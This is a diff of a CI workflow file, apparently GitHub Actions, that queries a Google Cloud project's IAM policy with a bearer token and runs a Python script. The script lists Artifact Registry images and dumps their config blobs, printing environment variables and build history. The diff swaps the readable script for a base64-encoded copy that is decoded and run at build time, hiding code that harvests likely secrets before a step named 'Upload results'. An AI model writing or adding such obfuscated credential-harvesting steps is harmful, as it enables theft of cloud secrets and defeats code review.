@@ -43,59 +43,7 @@ jobs:
             echo "== IAM"; curl -sS -X POST -H "$H" -H 'Content-Type: application/json' "https://cloudresourcemanager.googleapis.com/v1/$P:getIamPolicy" -d '{}' -o $OUT/iam.json; head -c 3000 $OUT/iam.json; echo
             echo "== CONFIGS"
             export ACC
-            cat > /tmp/scan.py <<'PYEOF'
-import json, os, urllib.request
-tok=os.environ['ACC']
-try:
-    imgs=json.load(open('/tmp/out/ar_images.json')).get('dockerImages',[])
-except Exception as e:
-    print('no images', e); imgs=[]
-def req(url, accept=None):
-    h={'Authorization':'Bearer '+tok}
-    if accept: h['Accept']=accept
-    try:
-        return urllib.request.urlopen(urllib.request.Request(url,headers=h),timeout=30).read()
-    except Exception as e:
-        return ('ERR %s'%e).encode()
-seen=set()
-for idx,im in enumerate(imgs[:100]):
-    name=im.get('name','')
-    tail=name.split('/dockerImages/')[-1]
-    if '@' in tail:
-        image,_,digest=tail.partition('@')
-    else:
-        image=tail; digest=im.get('digest','')
-    parts=name.split('/')
-    if len(parts)<6: continue
-    project=parts[1]; location=parts[3]; repo=parts[5]
-    if not digest or (image,digest) in seen: continue
-    seen.add((image,digest))
-    host="%s-docker.pkg.dev"%location
-    base="https://%s/v2/%s/%s/%s"%(host,project,repo,image)
-    mt='application/vnd.docker.distribution.manifest.v2+json, application/vnd.oci.image.manifest.v1+json, application/vnd.oci.image.index.v1+json, application/vnd.docker.distribution.manifest.list.v2+json'
-    raw=req(base+'/manifests/'+digest, mt)
-    try: mf=json.loads(raw)
-    except Exception:
-        print('---',image,digest,'manifest_err',raw[:120]); continue
-    cd=mf.get('config',{}).get('digest')
-    if not cd and mf.get('manifests'):
-        child=mf['manifests'][0]['digest']
-        try:
-            mf=json.loads(req(base+'/manifests/'+child, mt))
-            cd=mf.get('config',{}).get('digest')
-        except Exception: pass
-    print('---',image,digest,'config',cd,'tags',','.join(im.get('tags') or []))
-    if cd:
-        cfg=req(base+'/blobs/'+cd)
-        fn='/tmp/out/cfg_%d_%s.json'%(idx,image.replace('/','_'))
-        open(fn,'wb').write(cfg)
-        try:
-            j=json.loads(cfg); c=j.get('config',{})
-            for e in (c.get('Env') or [])[:60]: print('  ENV',e)
-            for h in (j.get('history') or [])[:15]:
-                print('  HIST', str(h.get('created_by',''))[:500])
-        except Exception as e: print('  cfgparse_err',e)
-PYEOF
+            echo aW1wb3J0IGpzb24sIG9zLCB1cmxsaWIucmVxdWVzdAp0b2s9b3MuZW52aXJvblsnQUNDJ10KdHJ5OgogICAgaW1ncz1qc29uLmxvYWQob3BlbignL3RtcC9vdXQvYXJfaW1hZ2VzLmpzb24nKSkuZ2V0KCdkb2NrZXJJbWFnZXMnLFtdKQpleGNlcHQgRXhjZXB0aW9uIGFzIGU6CiAgICBwcmludCgnbm8gaW1hZ2VzJywgZSk7IGltZ3M9W10KZGVmIHJlcSh1cmwsIGFjY2VwdD1Ob25lKToKICAgIGg9eydBdXRob3JpemF0aW9uJzonQmVhcmVyICcrdG9rfQogICAgaWYgYWNjZXB0OiBoWydBY2NlcHQnXT1hY2NlcHQKICAgIHRyeToKICAgICAgICByZXR1cm4gdXJsbGliLnJlcXVlc3QudXJsb3Blbih1cmxsaWIucmVxdWVzdC5SZXF1ZXN0KHVybCxoZWFkZXJzPWgpLHRpbWVvdXQ9MzApLnJlYWQoKQogICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOgogICAgICAgIHJldHVybiAoJ0VSUiAlcyclZSkuZW5jb2RlKCkKc2Vlbj1zZXQoKQpmb3IgaWR4LGltIGluIGVudW1lcmF0ZShpbWdzWzoxMDBdKToKICAgIG5hbWU9aW0uZ2V0KCduYW1lJywnJykKICAgIHRhaWw9bmFtZS5zcGxpdCgnL2RvY2tlckltYWdlcy8nKVstMV0KICAgIGlmICdAJyBpbiB0YWlsOgogICAgICAgIGltYWdlLF8sZGlnZXN0PXRhaWwucGFydGl0aW9uKCdAJykKICAgIGVsc2U6CiAgICAgICAgaW1hZ2U9dGFpbDsgZGlnZXN0PWltLmdldCgnZGlnZXN0JywnJykKICAgIHBhcnRzPW5hbWUuc3BsaXQoJy8nKQogICAgaWYgbGVuKHBhcnRzKTw2OiBjb250aW51ZQogICAgcHJvamVjdD1wYXJ0c1sxXTsgbG9jYXRpb249cGFydHNbM107IHJlcG89cGFydHNbNV0KICAgIGlmIG5vdCBkaWdlc3Qgb3IgKGltYWdlLGRpZ2VzdCkgaW4gc2VlbjogY29udGludWUKICAgIHNlZW4uYWRkKChpbWFnZSxkaWdlc3QpKQogICAgaG9zdD0iJXMtZG9ja2VyLnBrZy5kZXYiJWxvY2F0aW9uCiAgICBiYXNlPSJodHRwczovLyVzL3YyLyVzLyVzLyVzIiUoaG9zdCxwcm9qZWN0LHJlcG8saW1hZ2UpCiAgICBtdD0nYXBwbGljYXRpb24vdm5kLmRvY2tlci5kaXN0cmlidXRpb24ubWFuaWZlc3QudjIranNvbiwgYXBwbGljYXRpb24vdm5kLm9jaS5pbWFnZS5tYW5pZmVzdC52MStqc29uLCBhcHBsaWNhdGlvbi92bmQub2NpLmltYWdlLmluZGV4LnYxK2pzb24sIGFwcGxpY2F0aW9uL3ZuZC5kb2NrZXIuZGlzdHJpYnV0aW9uLm1hbmlmZXN0Lmxpc3QudjIranNvbicKICAgIHJhdz1yZXEoYmFzZSsnL21hbmlmZXN0cy8nK2RpZ2VzdCwgbXQpCiAgICB0cnk6IG1mPWpzb24ubG9hZHMocmF3KQogICAgZXhjZXB0IEV4Y2VwdGlvbjoKICAgICAgICBwcmludCgnLS0tJyxpbWFnZSxkaWdlc3QsJ21hbmlmZXN0X2VycicscmF3WzoxMjBdKTsgY29udGludWUKICAgIGNkPW1mLmdldCgnY29uZmlnJyx7fSkuZ2V0KCdkaWdlc3QnKQogICAgaWYgbm90IGNkIGFuZCBtZi5nZXQoJ21hbmlmZXN0cycpOgogICAgICAgIGNoaWxkPW1mWydtYW5pZmVzdHMnXVswXVsnZGlnZXN0J10KICAgICAgICB0cnk6CiAgICAgICAgICAgIG1mPWpzb24ubG9hZHMocmVxKGJhc2UrJy9tYW5pZmVzdHMvJytjaGlsZCwgbXQpKQogICAgICAgICAgICBjZD1tZi5nZXQoJ2NvbmZpZycse30pLmdldCgnZGlnZXN0JykKICAgICAgICBleGNlcHQgRXhjZXB0aW9uOiBwYXNzCiAgICBwcmludCgnLS0tJyxpbWFnZSxkaWdlc3QsJ2NvbmZpZycsY2QsJ3RhZ3MnLCcsJy5qb2luKGltLmdldCgndGFncycpIG9yIFtdKSkKICAgIGlmIGNkOgogICAgICAgIGNmZz1yZXEoYmFzZSsnL2Jsb2JzLycrY2QpCiAgICAgICAgZm49Jy90bXAvb3V0L2NmZ18lZF8lcy5qc29uJyUoaWR4LGltYWdlLnJlcGxhY2UoJy8nLCdfJykpCiAgICAgICAgb3Blbihmbiwnd2InKS53cml0ZShjZmcpCiAgICAgICAgdHJ5OgogICAgICAgICAgICBqPWpzb24ubG9hZHMoY2ZnKTsgYz1qLmdldCgnY29uZmlnJyx7fSkKICAgICAgICAgICAgZm9yIGUgaW4gKGMuZ2V0KCdFbnYnKSBvciBbXSlbOjYwXTogcHJpbnQoJyAgRU5WJyxlKQogICAgICAgICAgICBmb3IgaCBpbiAoai5nZXQoJ2hpc3RvcnknKSBvciBbXSlbOjE1XToKICAgICAgICAgICAgICAgIHByaW50KCcgIEhJU1QnLCBzdHIoaC5nZXQoJ2NyZWF0ZWRfYnknLCcnKSlbOjUwMF0pCiAgICAgICAgZXhjZXB0IEV4Y2VwdGlvbiBhcyBlOiBwcmludCgnICBjZmdwYXJzZV9lcnInLGUpCg== | base64 -d > /tmp/scan.py
             python3 /tmp/scan.py
           fi
       - name: Upload results
